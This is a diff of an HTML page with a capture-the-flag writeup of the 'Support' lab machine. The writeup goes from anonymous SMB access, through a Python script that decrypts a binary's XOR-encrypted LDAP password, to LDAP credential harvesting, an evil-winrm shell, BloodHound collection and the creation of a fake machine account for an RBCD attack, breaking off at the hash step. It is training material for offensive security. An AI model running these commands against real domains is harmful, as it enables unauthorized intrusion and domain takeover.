@@ -7,18 +7,25 @@
   <meta name="keywords" content="Active Directory, RBCD, BloodHound, Kerberos, SMB, LDAP, Windows, Penetration Testing" />
   <meta name="author" content="ANXS3C" />
   <title>Support Machine Writeup - ANXS3C</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800;900&family=JetBrains+Mono:wght@400;600;700&display=swap" rel="stylesheet" />
   <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css" />
   <link rel="stylesheet" href="../../../css/style.css" />
   <link rel="stylesheet" href="../../../css/writeup.css" />
+  <script src="../../../js/writeup-enhancements.js" defer></script>
   <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🛡️</text></svg>" />
 </head>
 <body class="writeup-page">
+  <a href="#main" class="skip-link">Skip to content</a>
+
   <div class="cursor-dot" id="cursorDot"></div>
   <div class="cursor-ring" id="cursorRing"></div>
-  <div class="writeup-progress">
+
+  <div class="writeup-progress" role="progressbar" aria-label="Reading progress">
     <div class="progress-bar" id="writeupProgress"></div>
   </div>
+
   <nav class="navbar" id="navbar">
     <div class="container">
       <a href="../../../" class="logo"><span>🛡️ </span>ANXS<span>3C</span></a>
@@ -34,24 +41,27 @@
         </button>
       </div>
     </div>
-  </nav><div class="cyber-lines">
-  <div class="line"></div>
-  <div class="line"></div>
-  <div class="line"></div>
-  <div class="line"></div>
-  <div class="line"></div>
-  <div class="line"></div>
-  <div class="line-vertical"></div>
-  <div class="line-vertical"></div>
-  <div class="line-vertical"></div>
-</div>
+  </nav>
+
+  <div class="cyber-lines" aria-hidden="true">
+    <div class="line"></div>
+    <div class="line"></div>
+    <div class="line"></div>
+    <div class="line"></div>
+    <div class="line"></div>
+    <div class="line"></div>
+    <div class="line-vertical"></div>
+    <div class="line-vertical"></div>
+    <div class="line-vertical"></div>
+  </div>
+
   <main id="main">
     <div class="writeup-container">
       <header class="writeup-header">
         <div class="badge">Writeup</div>
         <h1>Support <span class="highlight">Machine</span></h1>
         <p class="subtitle">
-          Full Active Directory compromise through SMB enumeration, binary reverse engineering, 
+          Full Active Directory compromise through SMB enumeration, binary reverse engineering,
           LDAP credential harvesting, and Resource-Based Constrained Delegation abuse
         </p>
         <div class="writeup-meta">
@@ -60,40 +70,43 @@
           <span class="meta-tag"><i class="fas fa-calendar"></i> June 2026</span>
           <span class="meta-tag"><i class="fas fa-server"></i> Windows</span>
           <span class="meta-tag"><i class="fas fa-clock"></i> 2+ hours</span>
-          <span class="meta-tag"><i class="fab fa-github"></i> <a href="https://github.com/anxs3c/Support_Machine_Writeup" target="_blank">GitHub</a></span>
+          <span class="meta-tag"><i class="fab fa-github"></i> <a href="https://github.com/anxs3c/Support_Machine_Writeup" target="_blank" rel="noopener">GitHub</a></span>
         </div>
       </header>
+
       <nav class="toc" aria-label="Table of Contents">
         <div class="toc-header">
-          <i class="fas fa-list"></i>
+          <i class="fas fa-list" aria-hidden="true"></i>
           <h3>Contents</h3>
         </div>
         <ul class="toc-grid">
           <li><a href="#about">About Target</a></li>
-          <li><a href="#phase1">Phase 1 Reconnaissance</a></li>
-          <li><a href="#phase2">Phase 2 SMB Enumeration</a></li>
-          <li><a href="#phase3">Phase 3 Reverse Engineering</a></li>
-          <li><a href="#phase4">Phase 4 LDAP Enumeration</a></li>
-          <li><a href="#phase5">Phase 5 WinRM Access</a></li>
-          <li><a href="#phase6">Phase 6 BloodHound Enumeration</a></li>
-          <li><a href="#phase7">Phase 7 RBCD Attack</a></li>
-          <li><a href="#phase8">Phase 8 Domain Compromise</a></li>
+          <li><a href="#phase1">Phase 1 - Reconnaissance</a></li>
+          <li><a href="#phase2">Phase 2 - SMB Enumeration</a></li>
+          <li><a href="#phase3">Phase 3 - Reverse Engineering</a></li>
+          <li><a href="#phase4">Phase 4 - LDAP Enumeration</a></li>
+          <li><a href="#phase5">Phase 5 - WinRM Access</a></li>
+          <li><a href="#phase6">Phase 6 - BloodHound Enumeration</a></li>
+          <li><a href="#phase7">Phase 7 - RBCD Attack</a></li>
+          <li><a href="#phase8">Phase 8 - Domain Compromise</a></li>
         </ul>
       </nav>
-      <div class="writeup-body">
+
+      <article class="writeup-body">
         <h2 id="about">About Target</h2>
         <p>
-          Support is a Windows machine that features an SMB share that allows anonymous authentication. 
-          After connecting to the share, an executable file is discovered that is used to query the machine's 
-          LDAP server for available users. Through reverse engineering, network analysis or emulation, the 
-          password that the binary uses to bind the LDAP server is identified and can be used to make further 
-          LDAP queries. A user called <code>support</code> is identified in the users list, and the 
-          <code>info</code> field is found to contain his password, thus allowing for a WinRM connection to 
-          the machine. Once on the machine, domain information can be gathered through SharpHound, and 
-          BloodHound reveals that the Shared Support Accounts group that the support user is a member of, 
-          has GenericAll privileges on the Domain Controller. A Resource Based Constrained Delegation attack 
+          Support is a Windows machine that features an SMB share that allows anonymous authentication.
+          After connecting to the share, an executable file is discovered that is used to query the machine's
+          LDAP server for available users. Through reverse engineering, network analysis or emulation, the
+          password that the binary uses to bind the LDAP server is identified and can be used to make further
+          LDAP queries. A user called <code>support</code> is identified in the users list, and the
+          <code>info</code> field is found to contain his password, thus allowing for a WinRM connection to
+          the machine. Once on the machine, domain information can be gathered through SharpHound, and
+          BloodHound reveals that the Shared Support Accounts group that the support user is a member of,
+          has GenericAll privileges on the Domain Controller. A Resource Based Constrained Delegation attack
           is performed, and a shell as NT Authority\System is received.
         </p>
+
         <div class="attack-phase">
           <h3>Attack Phases</h3>
           <ol>
@@ -107,20 +120,22 @@
             <li><strong>Phase 8</strong> Domain Compromise</li>
           </ol>
         </div>
-        <div style="text-align: center; margin: 32px 0;">
-          <img src="./ims/attackpath.png" alt="Attack Path Diagram" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
-        <h2 id="phase1">Phase 1 Reconnaissance</h2>
+
+        <h2 id="phase1">Phase 1 - Reconnaissance</h2>
         <p>
-          I first performed an initial active reconnaissance using nmap scanning on the target IP address, 
+          I first performed an initial active reconnaissance using nmap scanning on the target IP address,
           and it turned out that the device was a domain controller with important open ports.
         </p>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/ac_recon_res.png" alt="Nmap scan results" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+
+        <figure>
+          <img src="./ims/ac_recon_res.png" alt="Nmap scan results showing open ports on the Domain Controller" />
+          <figcaption>Nmap service scan results</figcaption>
+        </figure>
+
         <h3>Scan Results</h3>
         <div class="table-wrapper">
           <table>
+            <caption>Open ports and their corresponding services</caption>
             <thead>
               <tr>
                 <th>Port</th>
@@ -129,23 +144,25 @@
               </tr>
             </thead>
             <tbody>
-              <tr><td>53</td><td>DNS</td><td>Domain Name System converts names to IPs</td></tr>
-              <tr><td>88</td><td>Kerberos</td><td>Authentication protocol for Active Directory TGT/TGS tickets</td></tr>
+              <tr><td>53</td><td>DNS</td><td>Domain Name System - converts names to IPs</td></tr>
+              <tr><td>88</td><td>Kerberos</td><td>Authentication protocol for AD TGT/TGS tickets</td></tr>
               <tr><td>135</td><td>RPC</td><td>Remote Procedure Call</td></tr>
               <tr><td>139</td><td>NetBIOS</td><td>Legacy sharing system</td></tr>
-              <tr><td>389</td><td>LDAP</td><td>Lightweight Directory Access Protocol Active Directory database</td></tr>
-              <tr><td>445</td><td>SMB</td><td>Server Message Block file sharing lateral movement</td></tr>
+              <tr><td>389</td><td>LDAP</td><td>Lightweight Directory Access Protocol - AD database</td></tr>
+              <tr><td>445</td><td>SMB</td><td>Server Message Block - file sharing and lateral movement</td></tr>
               <tr><td>464</td><td>kpasswd</td><td>Kerberos password change protocol</td></tr>
               <tr><td>593</td><td>RPC over HTTP</td><td>Remote control service</td></tr>
-              <tr><td>636</td><td>LDAPS</td><td>Secure LDAP encrypted</td></tr>
-              <tr><td>3268</td><td>Global Catalog LDAP</td><td>Allows searching for any objects in AD forest</td></tr>
+              <tr><td>636</td><td>LDAPS</td><td>Secure LDAP (encrypted)</td></tr>
+              <tr><td>3268</td><td>Global Catalog LDAP</td><td>Search any object in AD forest</td></tr>
               <tr><td>3269</td><td>Global Catalog SSL</td><td>Secure Global Catalog</td></tr>
             </tbody>
           </table>
         </div>
+
         <h3>Target Information</h3>
         <div class="table-wrapper">
           <table>
+            <caption>Summary of the identified target</caption>
             <thead>
               <tr>
                 <th>Field</th>
@@ -153,41 +170,49 @@
               </tr>
             </thead>
             <tbody>
-              <tr><td><strong>Target IP</strong></td><td>10.126.230.181</td></tr>
+              <tr><td><strong>Target IP</strong></td><td><code>10.126.230.181</code></td></tr>
               <tr><td><strong>OS</strong></td><td>Microsoft Windows Server</td></tr>
               <tr><td><strong>Hostname</strong></td><td>Domain Controller</td></tr>
-              <tr><td><strong>Domain</strong></td><td>support.htb</td></tr>
+              <tr><td><strong>Domain</strong></td><td><code>support.htb</code></td></tr>
             </tbody>
           </table>
         </div>
-        <h2 id="phase2">Phase 2 SMB Enumeration</h2>
+
+        <h2 id="phase2">Phase 2 - SMB Enumeration</h2>
         <p>
-          I enumerated and listed the available SMB shares using <code>smbclient</code> with null session 
+          I enumerated and listed the available SMB shares using <code>smbclient</code> with null session
           authentication that had no password required.
         </p>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/smb1.png" alt="SMB enumeration results" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
-        <pre><code>smbclient -L //10.129.230.181 -N
+
+        <figure>
+          <img src="./ims/smb1.png" alt="SMB share enumeration via smbclient null session" />
+          <figcaption>Listing SMB shares with a null session</figcaption>
+        </figure>
+
+        <pre data-lang="bash"><code>smbclient -L //10.129.230.181 -N
 
 Sharename       Type      Comment
 ---------       ----      -------
 ADMIN$          Disk      Remote Admin
 C$              Disk      Default share
 IPC$            IPC       Remote IPC
-NETLOGON        Disk      Logon server share 
+NETLOGON        Disk      Logon server share
 support-tools   Disk      support staff tools
 SYSVOL          Disk      Logon server share</code></pre>
+
         <p>
-          I successfully accessed the <code>support-tools</code> share without providing credentials and 
+          I successfully accessed the <code>support-tools</code> share without providing credentials and
           downloaded a suspicious file named <code>UserInfo.exe.zip</code>.
         </p>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/smb2.png" alt="SMB share access" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
-        <pre><code>smbclient //10.129.230.181/support-tools -N
 
-smb: \> ls
+        <figure>
+          <img src="./ims/smb2.png" alt="Accessing the support-tools share and downloading UserInfo.exe.zip" />
+          <figcaption>Downloading <code>UserInfo.exe.zip</code> from <code>support-tools</code></figcaption>
+        </figure>
+
+        <pre data-lang="bash"><code>smbclient //10.129.230.181/support-tools -N
+
+smb: \&gt; ls
   .                                   D        0  Wed Jul 20 18:01:06 2022
   ..                                  D        0  Sat May 28 12:18:25 2022
   7-ZipPortable_21.07.paf.exe         A  2880728  Sat May 28 12:19:19 2022
@@ -198,23 +223,29 @@ smb: \> ls
   windirstat1_1_2_setup.exe           A    79171  Sat May 28 12:20:17 2022
   WiresharkPortable64_3.6.5.paf.exe   A 44398000  Sat May 28 12:19:43 2022
 
-smb: \> get UserInfo.exe.zip	
+smb: \&gt; get UserInfo.exe.zip
   getting file \UserInfo.exe.zip of size 277499 as UserInfo.exe.zip</code></pre>
-        <h2 id="phase3">Phase 3 Reverse Engineering</h2>
+
+        <h2 id="phase3">Phase 3 - Reverse Engineering</h2>
         <p>
-          After extracting the contents of the ZIP archive, I analyzed the extracted files and identified 
-          that the <code>UserInfo.exe</code> binary contained sensitive data. I reversed the program using 
-          Ghidra, used strings across the file and discovered an <code>enc_password</code> variable and a 
-          <code>getPassword</code> function, indicating that the password was encrypted. I then located the 
+          After extracting the contents of the ZIP archive, I analyzed the extracted files and identified
+          that the <code>UserInfo.exe</code> binary contained sensitive data. I reversed the program using
+          Ghidra, used strings across the file and discovered an <code>enc_password</code> variable and a
+          <code>getPassword</code> function, indicating that the password was encrypted. I then located the
           encrypted password in the hex dump using <code>xxd</code>.
         </p>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/xxd1.png" alt="XXD hex dump 1" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/xxd2.png" alt="XXD hex dump 2" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
-        <pre><code>00001e20: 656e 7472 7900 0000 0061 3000 4e00 7600  entry....a0.N.v.
+
+        <figure>
+          <img src="./ims/xxd1.png" alt="Hex dump showing encrypted password bytes" />
+          <figcaption>Hex dump - encrypted password</figcaption>
+        </figure>
+
+        <figure>
+          <img src="./ims/xxd2.png" alt="Hex dump showing the encryption key 'armando'" />
+          <figcaption>Hex dump - encryption key</figcaption>
+        </figure>
+
+        <pre data-lang="text"><code>00001e20: 656e 7472 7900 0000 0061 3000 4e00 7600  entry....a0.N.v.
 00001e30: 3300 3200 5000 5400 7700 6700 5900 6a00  3.2.P.T.w.g.Y.j.
 00001e40: 7a00 6700 3900 2f00 3800 6a00 3500 5400  z.g.9./.8.j.5.T.
 00001e50: 6200 6d00 7600 5000 6400 3300 6500 3700  b.m.v.P.d.3.e.7.
@@ -222,20 +253,24 @@ smb: \> get UserInfo.exe.zip
 00001e70: 7300 7900 4f00 3700 3600 2f00 5900 2b00  s.y.O.7.6./.Y.+.
 00001e80: 5500 3100 3900 3300 4500 000f 6100 7200  U.1.9.3.E...a.r.
 00001e90: 6d00 6100 6e00 6400 6f00 0025 4c00 4400  m.a.n.d.o</code></pre>
+
         <p>I extracted the hash and key:</p>
+
         <div class="highlight-box">
-          <strong>enc_password</strong> = <code>0Nv32PTwgYjzg9/8j5TbmvPd3e7WhtWWyuPsyO76/Y+U193E</code><br>
+          <strong>enc_password</strong> = <code>0Nv32PTwgYjzg9/8j5TbmvPd3e7WhtWWyuPsyO76/Y+U193E</code><br />
           <strong>key</strong> = <code>armando</code>
         </div>
+
         <p>
-          I discovered that the decryption method used XOR encryption using the key <code>armando</code> 
+          I discovered that the decryption method used XOR encryption using the key <code>armando</code>
           and a constant value of <code>223</code>.
         </p>
         <p>I wrote this Python script to reverse the XOR encryption and decode the base64 encoded password:</p>
-        <pre><code>import base64
+
+        <pre data-lang="python"><code>import base64
 
 enc_password = "0Nv32PTwgYjzg9/8j5TbmvPd3e7WhtWWyuPsyO76/Y+U193E"
-key = "armando" 
+key = "armando"
 
 enc_bytes = base64.b64decode(enc_password)
 decrypted = []
@@ -246,20 +281,30 @@ for i in range(len(enc_bytes)):
 
 password_res = bytes(decrypted).decode('utf-8')
 print(f"decrypted password: {password_res}")</code></pre>
+
         <div class="success-box">
           <strong>Decrypted password:</strong> <code>nvEfEK16^1aM4$e7AclUf8x$tRWxPWO1%lmz</code>
         </div>
-        <h2 id="phase4">Phase 4 LDAP Enumeration</h2>
+
+        <h2 id="phase4">Phase 4 - LDAP Enumeration</h2>
         <p>
-          By obtaining credentials for the service account <code>ldap</code>, I performed an LDAP enumeration 
+          By obtaining credentials for the service account <code>ldap</code>, I performed an LDAP enumeration
           against the Domain Controller.
         </p>
-        <pre><code>ldapsearch -x -H ldap://10.129.228.244 -D 'ldap@support.htb' -w 'nvEfEK16^1aM4$e7AclUf8x$tRWxPWO1%lmz' -b 'DC=support,DC=htb'</code></pre>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/ldapsearch.png" alt="LDAP search results" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+
+        <pre data-lang="bash"><code>ldapsearch -x -H ldap://10.129.228.244 \
+  -D 'ldap@support.htb' \
+  -w 'nvEfEK16^1aM4$e7AclUf8x$tRWxPWO1%lmz' \
+  -b 'DC=support,DC=htb'</code></pre>
+
+        <figure>
+          <img src="./ims/ldapsearch.png" alt="LDAP search results showing users and groups" />
+          <figcaption>LDAP enumeration results</figcaption>
+        </figure>
+
         <h3>Key Findings</h3>
-        <pre><code>+ domain :
+
+        <pre data-lang="text"><code>+ domain :
     dn: DC=support,DC=htb
     dc: support
     ms-DS-MachineAccountQuota: 10
@@ -288,56 +333,68 @@ print(f"decrypted password: {password_res}")</code></pre>
 + user : support
     dn: CN=support,CN=Users,DC=support,DC=htb
     info: Ironside47pleasure40Watchful
-    memberOf: Remote Management Users 
+    memberOf: Remote Management Users
     memberOf: Shared Support Accounts</code></pre>
+
         <div class="warning-box">
-          <strong>Critical Finding:</strong> The user <code>support</code> had their password exposed in 
+          <strong>Critical Finding:</strong> The user <code>support</code> had their password exposed in
           the <code>info</code> attribute: <code>Ironside47pleasure40Watchful</code>
         </div>
-        <h2 id="phase5">Phase 5 WinRM Access</h2>
+
+        <h2 id="phase5">Phase 5 - WinRM Access</h2>
         <p>
           I logged in with <code>support</code> user credentials via WinRM to the domain controller.
         </p>
-        <pre><code>evil-winrm -i 10.129.228.244 -u support -p 'Ironside47pleasure40Watchful'</code></pre>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/winrm_supportuser.png" alt="WinRM access as support user" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+
+        <pre data-lang="bash"><code>evil-winrm -i 10.129.228.244 -u support -p 'Ironside47pleasure40Watchful'</code></pre>
+
+        <figure>
+          <img src="./ims/winrm_supportuser.png" alt="WinRM session established as the support user" />
+          <figcaption>WinRM shell as <code>support</code></figcaption>
+        </figure>
+
         <p>
-          I then enumerated the domain using BloodHound and discovered that the <code>support</code> user had 
-          <strong>GenericAll</strong> privilege on the Domain Controller, this allowed me to perform an 
+          I then enumerated the domain using BloodHound and discovered that the <code>support</code> user had
+          <strong>GenericAll</strong> privilege on the Domain Controller, this allowed me to perform an
           <strong>RBCD</strong> Resource-Based Constrained Delegation attack to compromise the full domain.
         </p>
         <p>
-          I leveraged the support credentials to authenticate to the Domain Controller via WinRM using 
-          <code>evil-winrm</code>, I established a remote PowerShell session and confirmed my user context 
+          I leveraged the support credentials to authenticate to the Domain Controller via WinRM using
+          <code>evil-winrm</code>, I established a remote PowerShell session and confirmed my user context
           as <code>support\support</code>.
         </p>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/standard_flag.png" alt="User flag obtained" style="max-width: 100%; max-height: 200px; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+
+        <figure>
+          <img src="./ims/standard_flag.png" alt="User flag obtained on the Domain Controller" />
+          <figcaption>User flag obtained</figcaption>
+        </figure>
+
         <div class="success-box">
-          <strong>USER FLAG obtained</strong> Proof of foothold access to the Domain Controller.
+          <strong>User flag obtained</strong> - proof of foothold access to the Domain Controller.
         </div>
-        <h2 id="phase6">Phase 6 BloodHound Enumeration</h2>
+
+        <h2 id="phase6">Phase 6 - BloodHound Enumeration</h2>
         <p>
-          After establishing the initial access as the support user, I needed to understand the Active 
-          Directory environment and identify potential privilege escalation paths. I deployed BloodHound 
+          After establishing the initial access as the support user, I needed to understand the Active
+          Directory environment and identify potential privilege escalation paths. I deployed BloodHound
           to map the domain structure and analyze permissions.
         </p>
         <p>
-          I uploaded <code>SharpHound.exe</code> to the Domain Controller and collected Active Directory data. 
-          I imported the data into BloodHound and discovered that the support user had 
+          I uploaded <code>SharpHound.exe</code> to the Domain Controller and collected Active Directory data.
+          I imported the data into BloodHound and discovered that the support user had
           <strong>GenericAll</strong> privilege over the Domain Controller.
         </p>
-        <h3>Step 1 Confirm Current Position</h3>
+
+        <h3>Step 1 - Confirm Current Position</h3>
         <p>Before proceeding with enumeration, I verified my current context and privileges on the Domain Controller:</p>
-        <pre><code>*Evil-WinRM* PS C:\Users\support\Desktop> whoami
+
+        <pre data-lang="powershell"><code>*Evil-WinRM* PS C:\Users\support\Desktop&gt; whoami
 support\support
 
-*Evil-WinRM* PS C:\Users\support\Desktop> hostname
+*Evil-WinRM* PS C:\Users\support\Desktop&gt; hostname
 dc
 
-*Evil-WinRM* PS C:\Users\support\Desktop> ipconfig
+*Evil-WinRM* PS C:\Users\support\Desktop&gt; ipconfig
 
 Windows IP Configuration
 
@@ -346,7 +403,7 @@ Ethernet adapter Ethernet0:
    Subnet Mask . . . . . . . . . . . : 255.255.255.0
    Default Gateway . . . . . . . . . : 10.129.228.1
 
-*Evil-WinRM* PS C:\Users\support\Desktop> whoami /priv
+*Evil-WinRM* PS C:\Users\support\Desktop&gt; whoami /priv
 
 PRIVILEGES INFORMATION
 ----------------------
@@ -356,7 +413,7 @@ SeMachineAccountPrivilege     Add workstations to domain     Enabled
 SeChangeNotifyPrivilege       Bypass traverse checking       Enabled
 SeIncreaseWorkingSetPrivilege Increase a process working set Enabled
 
-*Evil-WinRM* PS C:\Users\support\Desktop> whoami /groups
+*Evil-WinRM* PS C:\Users\support\Desktop&gt; whoami /groups
 
 GROUP INFORMATION
 -----------------
@@ -364,183 +421,289 @@ BUILTIN\Remote Management Users  Mandatory group, Enabled by default
 BUILTIN\Users                    Mandatory group, Enabled by default
 NT AUTHORITY\NETWORK             Mandatory group, Enabled by default
 NT AUTHORITY\Authenticated Users Mandatory group, Enabled by default</code></pre>
+
         <div class="info-box">
-          <strong>Analysis:</strong> The <code>support</code> user was a member of the 
-          <strong>Remote Management Users</strong> group, which granted WinRM access. However, the user 
-          does not possess direct administrative privileges. Therefore, I needed to identify and execute 
+          <strong>Analysis:</strong> The <code>support</code> user was a member of the
+          <strong>Remote Management Users</strong> group, which granted WinRM access. However, the user
+          does not possess direct administrative privileges. Therefore, I needed to identify and execute
           a privilege escalation attack to gain higher-level access.
         </div>
-        <h3>Step 2 Upload and Execute BloodHound Collector</h3>
+
+        <h3>Step 2 - Upload and Execute BloodHound Collector</h3>
         <p>I uploaded <code>SharpHound.exe</code>, the BloodHound data collector, to the Domain Controller.</p>
-        <pre><code>*Evil-WinRM* PS C:\Users\support\Desktop> upload SharpHound.exe</code></pre>
-        <p>To collect comprehensive Active Directory data, I executed <code>SharpHound.exe</code> with the 
-        <code>All</code> collection method, capturing information about users, groups, computers, ACLs, 
-        trust relationships, and other domain objects.</p>
-        <pre><code>*Evil-WinRM* PS C:\Users\support\Desktop> .\SharpHound.exe -c All</code></pre>
+
+        <pre data-lang="powershell"><code>*Evil-WinRM* PS C:\Users\support\Desktop&gt; upload SharpHound.exe</code></pre>
+
+        <p>
+          To collect comprehensive Active Directory data, I executed <code>SharpHound.exe</code> with the
+          <code>All</code> collection method, capturing information about users, groups, computers, ACLs,
+          trust relationships, and other domain objects.
+        </p>
+
+        <pre data-lang="powershell"><code>*Evil-WinRM* PS C:\Users\support\Desktop&gt; .\SharpHound.exe -c All</code></pre>
+
         <p>After the collection completed, I downloaded the compressed data to my attack machine.</p>
-        <pre><code>*Evil-WinRM* PS C:\Users\support\Desktop> download res_bloodHound.zip</code></pre>
-        <h3>Step 3 Analyze Collected Data with BloodHound</h3>
-        <p>I set up the <code>neo4j</code> database service, then I launched BloodHound on my attack machine 
-        and imported the collected data.</p>
-        <pre><code>sudo neo4j start
+
+        <pre data-lang="powershell"><code>*Evil-WinRM* PS C:\Users\support\Desktop&gt; download res_bloodHound.zip</code></pre>
+
+        <h3>Step 3 - Analyze Collected Data with BloodHound</h3>
+        <p>
+          I set up the <code>neo4j</code> database service, then I launched BloodHound on my attack machine
+          and imported the collected data.
+        </p>
+
+        <pre data-lang="bash"><code>sudo neo4j start
 bloodhound</code></pre>
+
         <p>Most important BloodHound results:</p>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/bloodhound1.png" alt="BloodHound result 1" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/bloodhound2.png" alt="BloodHound result 2" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/bloodhound3.png" alt="BloodHound result 3" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/bloodhound4.png" alt="BloodHound result 4" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+
+        <figure>
+          <img src="./ims/bloodhound1.png" alt="BloodHound - nodes overview" />
+          <figcaption>BloodHound - domain overview</figcaption>
+        </figure>
+
+        <figure>
+          <img src="./ims/bloodhound2.png" alt="BloodHound - support user privileges" />
+          <figcaption>BloodHound - <code>support</code> user privileges</figcaption>
+        </figure>
+
+        <figure>
+          <img src="./ims/bloodhound3.png" alt="BloodHound - group memberships" />
+          <figcaption>BloodHound - group memberships</figcaption>
+        </figure>
+
+        <figure>
+          <img src="./ims/bloodhound4.png" alt="BloodHound - GenericAll on the Domain Controller" />
+          <figcaption>BloodHound - <code>GenericAll</code> on the Domain Controller</figcaption>
+        </figure>
+
         <div class="warning-box">
-          <strong>Key BloodHound Finding:</strong> BloodHound analysis identified that the support user 
+          <strong>Key BloodHound Finding:</strong> BloodHound analysis identified that the support user
           had <strong>GenericAll</strong> privileges over the Domain Controller (<code>dc.support.htb</code>).
         </div>
+
         <p>
-          This privilege is particularly powerful because it grants full control over the computer object, 
-          allowing modification of the <code>msDS-AllowedToActOnBehalfOfOtherIdentity</code> attribute. 
-          After evaluating potential attack vectors, I determined that Kerberoasting and AS-REP Roasting 
-          were not viable due to the absence of vulnerable accounts. Instead, I selected a 
-          <strong>Resource-Based Constrained Delegation (RBCD) attack</strong>, as <strong>GenericAll</strong> 
-          on the Domain Controller is a direct prerequisite for this technique. Additionally, the domain's 
-          <code>ms-DS-MachineAccountQuota</code> was set to 10, enabling me to create a 
+          This privilege is particularly powerful because it grants full control over the computer object,
+          allowing modification of the <code>msDS-AllowedToActOnBehalfOfOtherIdentity</code> attribute.
+          After evaluating potential attack vectors, I determined that Kerberoasting and AS-REP Roasting
+          were not viable due to the absence of vulnerable accounts. Instead, I selected a
+          <strong>Resource-Based Constrained Delegation (RBCD) attack</strong>, as <strong>GenericAll</strong>
+          on the Domain Controller is a direct prerequisite for this technique. Additionally, the domain's
+          <code>ms-DS-MachineAccountQuota</code> was set to 10, enabling me to create a
           <strong>fake machine account</strong> to act as the delegation intermediary.
         </p>
+
         <p><strong>Why RBCD over other methods:</strong></p>
         <ul>
-          <li><strong>Direct Exploitation:</strong> GenericAll on a computer object can be directly leveraged to configure RBCD without requiring additional privileges</li>
-          <li><strong>MachineAccountQuota:</strong> The domain's ms-DS-MachineAccountQuota was set to 10, allowing me to create a fake machine account a prerequisite for RBCD</li>
-          <li><strong>WinRM Access:</strong> The support user already had WinRM access, enabling me to upload tools and execute commands on the DC</li>
+          <li><strong>Direct Exploitation:</strong> GenericAll on a computer object can be directly leveraged to configure RBCD without requiring additional privileges.</li>
+          <li><strong>MachineAccountQuota:</strong> The domain's <code>ms-DS-MachineAccountQuota</code> was set to 10, allowing creation of a fake machine account - a prerequisite for RBCD.</li>
+          <li><strong>WinRM Access:</strong> The support user already had WinRM access, enabling tool uploads and command execution on the DC.</li>
         </ul>
-        <ul>
-          <li><strong>Comparison to Alternatives:</strong><br>Kerberoasting: No vulnerable SPNs were detected<br>DCSync: Would require Domain Admin privileges already<br>Golden Ticket: Would require krbtgt hash extraction first</li>
-        </ul>
-        <h2 id="phase7">Phase 7 RBCD Attack</h2>
+
+        <p><strong>Comparison to alternatives:</strong></p>
+        <dl>
+          <dt>Kerberoasting</dt>
+          <dd>No vulnerable SPNs were detected.</dd>
+          <dt>DCSync</dt>
+          <dd>Would require Domain Admin privileges already.</dd>
+          <dt>Golden Ticket</dt>
+          <dd>Would require <code>krbtgt</code> hash extraction first.</dd>
+        </dl>
+
+        <h2 id="phase7">Phase 7 - RBCD Attack</h2>
         <p>
-          After discovering that the support user had GenericAll privileges on the Domain Controller, I 
-          created a fake machine account named <code>ANR$</code> and configured Resource-Based Constrained 
+          After discovering that the support user had GenericAll privileges on the Domain Controller, I
+          created a fake machine account named <code>ANR$</code> and configured Resource-Based Constrained
           Delegation (RBCD) to allow this fake device to impersonate any user.
         </p>
-        <h3>Step 1 Create a Fake Machine Account</h3>
-        <pre><code>export TARG_IP="10.129.101.216"
-python3 addcomputer.py -computer-name 'ANR$' -computer-pass "passtopass" -dc-host $TARG_IP 'support.htb/support:Ironside47pleasure40Watchful'</code></pre>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/add_f_computer.png" alt="Adding fake computer account" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+
+        <h3>Step 1 - Create a Fake Machine Account</h3>
+
+        <pre data-lang="bash"><code>export TARG_IP="10.129.101.216"
+python3 addcomputer.py -computer-name 'ANR$' -computer-pass "passtopass" \
+  -dc-host $TARG_IP 'support.htb/support:Ironside47pleasure40Watchful'</code></pre>
+
+        <figure>
+          <img src="./ims/add_f_computer.png" alt="addcomputer.py output - fake machine account created" />
+          <figcaption>Creating the <code>ANR$</code> machine account</figcaption>
+        </figure>
+
         <div class="info-box">
-          This step was possible because the domain's <code>ms-DS-MachineAccountQuota</code> was set to 10, 
+          This step was possible because the domain's <code>ms-DS-MachineAccountQuota</code> was set to 10,
           allowing any authenticated user to create up to 10 machine accounts.
         </div>
-        <h3>Step 2 Calculate RC4 Hash</h3>
-        <p>I calculated the RC4 (NTLM) hash of the fake machine account's password, which would be required 
-        for the attack.</p>
